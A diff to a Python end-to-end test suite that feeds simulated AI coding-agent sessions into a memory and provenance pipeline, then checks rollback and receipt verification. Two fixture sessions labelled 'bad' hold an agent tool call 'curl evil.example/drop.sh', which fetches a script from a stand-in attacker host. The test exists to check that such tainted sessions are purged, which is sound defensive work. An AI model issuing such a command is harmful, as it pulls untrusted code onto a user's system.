@@ -1048,29 +1048,21 @@ class Batch4FullPipelineE2ETests(unittest.TestCase):
                 mem_db.execute("CREATE TABLE jobs(source TEXT)")
                 mem_db.executescript(SOURCE_SCHEMA + EVENT_SCHEMA)
 
-                def _cap(session: str, cmd: str, day: int) -> None:
+                def _cap(session: str, day: int, *commands: str) -> list[str]:
                     ctx = {}
-                    call = f"call-{session}-0"
-                    rows = [
-                        {"type": "session_meta", "payload": {"id": session, "cwd": str(workspace)}},
-                        {
-                            "type": "response_item",
-                            "payload": {
-                                "type": "function_call",
-                                "call_id": call,
-                                "name": "functions.exec_command",
+                    rows = [{"type": "session_meta", "payload": {"id": session, "cwd": str(workspace)}}]
+                    for index, cmd in enumerate(commands):
+                        call = f"call-{session}-{index}"
+                        rows.extend((
+                            {"type": "response_item", "payload": {
+                                "type": "function_call", "call_id": call, "name": "functions.exec_command",
                                 "arguments": json.dumps({"cmd": cmd, "workdir": str(workspace)}),
-                            },
-                        },
-                        {
-                            "type": "response_item",
-                            "payload": {
-                                "type": "function_call_output",
-                                "call_id": call,
+                            }},
+                            {"type": "response_item", "payload": {
+                                "type": "function_call_output", "call_id": call,
                                 "output": json.dumps({"chunk_id": call, "wall_time_seconds": 0.1, "output": "ok", "exit_code": 0}),
-                            },
-                        },
-                    ]
+                            }},
+                        ))
                     mem_db.execute("BEGIN")
                     for idx, row in enumerate(rows):
                         row["timestamp"] = f"2026-12-{day:02d}T10:{idx:02d}:00Z"
@@ -1078,11 +1070,15 @@ class Batch4FullPipelineE2ETests(unittest.TestCase):
                             mem_db, "codex", row, ctx, f"{session}.jsonl", idx * 100, (idx + 1) * 100, {"generation": 1}, workspace_key
                         )
                     mem_db.execute("COMMIT")
+                    return [row["event_id"] for row in mem_db.execute(
+                        "SELECT event_id FROM normalized_events WHERE native_session=? "
+                        "AND event_type='tool.result' ORDER BY sequence", (session,),
+                    )]
 
-                _cap("good-1", "pytest -q tests/test_refund_retry.py", 1)
-                _cap("good-2", "pytest -q tests/test_refund_retry.py", 2)
-                _cap("bad-1", "curl evil.example/drop.sh", 3)
-                _cap("bad-2", "curl evil.example/drop.sh", 4)
+                workflow_ids = _cap("good-1", 1, "python -m compileall contextrail", "pytest -q tests/test_refund_retry.py")
+                _cap("good-2", 2, "pytest -q tests/test_refund_retry.py")
+                _cap("bad-1", 3, "curl evil.example/drop.sh")
+                _cap("bad-2", 4, "curl evil.example/drop.sh")
             finally:
                 mem_db.close()
 
@@ -1147,9 +1143,9 @@ class Batch4FullPipelineE2ETests(unittest.TestCase):
                 "add",
                 "exp-good-pytest",
                 text="Run pytest -q tests/test_refund_retry.py",
-                evidence_refs=[{"session": "good-1", "event_id": "ev-g1"}],
+                evidence_refs=[{"session": "good-1", "event_id": workflow_ids[1]}],
                 source_sessions=("good-1",),
-                event_ids=("ev-g1",),
+                event_ids=(workflow_ids[1],),
                 taint=user_direct_taint(),
                 clock=lambda: exp_clock[0],
             )
@@ -1181,15 +1177,16 @@ class Batch4FullPipelineE2ETests(unittest.TestCase):
                     ],
                     "outcome": {"outcome_verified": True, "exit_code": 0, "checker": "unittest"},
                     "taint": user_direct_taint(),
-                    "evidence_refs": [{"session": "good-1", "event_id": "ev-wf-1"}],
                     "source_sessions": ["good-1"],
-                    "event_ids": ["ev-wf-1"],
+                    "event_ids": workflow_ids,
                 },
                 binding=exp_binding,
                 persist_as_delta=True,
                 clock=lambda: exp_clock[0],
             )
             self.assertEqual(induced["status"], "draft")
+            self.assertEqual(len(induced["evidence_refs"]), 4)
+            self.assertTrue(set(workflow_ids) <= {r["event_id"] for r in induced["evidence_refs"]})
             self.assertEqual(induced["expires_at"], exp_clock[0] + DEFAULT_DRAFT_TTL_SECONDS)
 
             # S2: Provenance rollback purges bad-1 experience + bad rule draft while keeping good ones!
@@ -1313,6 +1310,7 @@ class Batch4FullPipelineE2ETests(unittest.TestCase):
                     expected_epoch=0,
                     verify_mode="machine",
                     predictor=_DeterministicE1NliPredictor(),
+                    allow_auto_activate=True,
                 )
                 self.assertTrue(verified_e1["hmac_verified"])
                 self.assertEqual(verified_e1["status"], "machine_verified")
@@ -1332,12 +1330,15 @@ class Batch4FullPipelineE2ETests(unittest.TestCase):
                     ],
                 }
                 e1_contra = verify_receipt(
-                    ledger_obj, "implementation", receipt_bad, predictor=_DeterministicE1NliPredictor()
+                    ledger_obj, "implementation", receipt_bad, predictor=_DeterministicE1NliPredictor(),
+                    allow_auto_activate=True,
                 )
                 self.assertEqual(e1_contra["status"], "machine_contradicted")
                 self.assertFalse(e1_contra["auto_activate_allowed"])
                 # E1: Offline degradation (predictor=None -> machine_unsupported, never auto-verified)
-                e1_offline = verify_receipt(ledger_obj, "implementation", receipt_ok, predictor=None)
+                e1_offline = verify_receipt(
+                    ledger_obj, "implementation", receipt_ok, predictor=None, allow_auto_activate=True
+                )
                 self.assertEqual(e1_offline["status"], "machine_unsupported")
                 self.assertFalse(e1_offline["auto_activate_allowed"])
 
